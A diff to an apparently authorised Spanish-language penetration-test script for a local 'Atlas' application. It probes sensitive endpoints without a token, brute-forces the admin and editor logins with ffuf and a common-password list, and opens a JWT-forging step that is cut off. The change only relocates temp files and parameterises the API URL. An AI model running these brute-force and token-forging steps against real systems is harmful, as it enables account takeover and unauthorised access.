@@ -1,27 +1,28 @@
 #!/usr/bin/env bash
 # Fase 3 - Pruebas de aplicacion y explotacion controlada (DENTRO de atlas-kali).
 #   docker exec atlas-kali bash /auditoria/scripts/02-explotacion.sh
-# Alcance: solo el entorno local de Atlas. Los datos sensibles se muestran redactados.
+# Requiere ~/.auditoria/secretos.txt (ver jwt_forja.py). Alcance: solo el entorno local de Atlas. Los datos sensibles se muestran redactados.
 set -u
 OUT=/auditoria/evidencias/03-explotacion; mkdir -p "$OUT"
-API=http://atlas-backend:4000
+API="${ATLAS_API:-${ATLAS_SCHEME:-http}://atlas-backend:4000}"
+WORK="$HOME/.auditoria"; mkdir -p "$WORK" && chmod 700 "$WORK"   # privado, no /tmp
 ts() { date '+%H:%M:%S'; }
 
 echo "[$(ts)] 1. Acceso sin autenticacion a endpoints sensibles (confirma DEF-SEC-01..04)"
 {
   printf "%-40s %s\n" "ENDPOINT (sin token)" "HTTP / bytes"
   for ep in /auditoria /usuarios/1 /empresas /roles /empresa-usuarios /contratos/1/file /metricas /docs/; do
-    r=$(curl -s -o /tmp/r -w "%{http_code}" "$API$ep"); printf "%-40s %s / %s\n" "GET $ep" "$r" "$(wc -c </tmp/r)"
+    r=$(curl -s -o "$WORK/r" -w "%{http_code}" "$API$ep"); printf "%-40s %s / %s\n" "GET $ep" "$r" "$(wc -c <"$WORK/r")"
   done
 } | tee "$OUT/01-acceso-sin-token.txt"
 
 echo "[$(ts)] 2. Fuerza bruta del login con ffuf (sin bloqueo ni CAPTCHA)"
-printf "123456\npassword\natlas\nqwerty\nadmin\nadmin123\neditor\n" > /tmp/claves.txt
+printf "123456\npassword\natlas\nqwerty\nadmin\nadmin123\neditor\n" > "$WORK/claves.txt"
 for u in admin editor; do
   ffuf -s -u $API/autenticacion/login -X POST -H 'Content-Type: application/json' \
-    -d "{\"nombre_usuario\":\"$u\",\"password\":\"FUZZ\"}" -w /tmp/claves.txt -t 4 -mc 200 -timeout 30 \
+    -d "{\"nombre_usuario\":\"$u\",\"password\":\"FUZZ\"}" -w "$WORK/claves.txt" -t 4 -mc 200 -timeout 30 \
     -of json -o "$OUT/02-ffuf-login-$u.json" > /dev/null 2>&1
-  python3 -c "import json;r=json.load(open('$OUT/02-ffuf-login-$u.json'))['results'];print('$u: '+(f'CLAVE ENCONTRADA tras {len(open(\"/tmp/claves.txt\").read().split())} intentos sin bloqueo -> '+r[0]['input']['FUZZ'][0]+'***' if r else 'no encontrada'))"
+  python3 -c "import json;r=json.load(open('$OUT/02-ffuf-login-$u.json'))['results'];print('$u: '+(f'CLAVE ENCONTRADA tras {len(open(\""$WORK/claves.txt"\").read().split())} intentos sin bloqueo -> '+r[0]['input']['FUZZ'][0]+'***' if r else 'no encontrada'))"
 done | tee "$OUT/02-fuerza-bruta-login.txt"
 
 echo "[$(ts)] 3. Forja de JWT con secretos publicos"
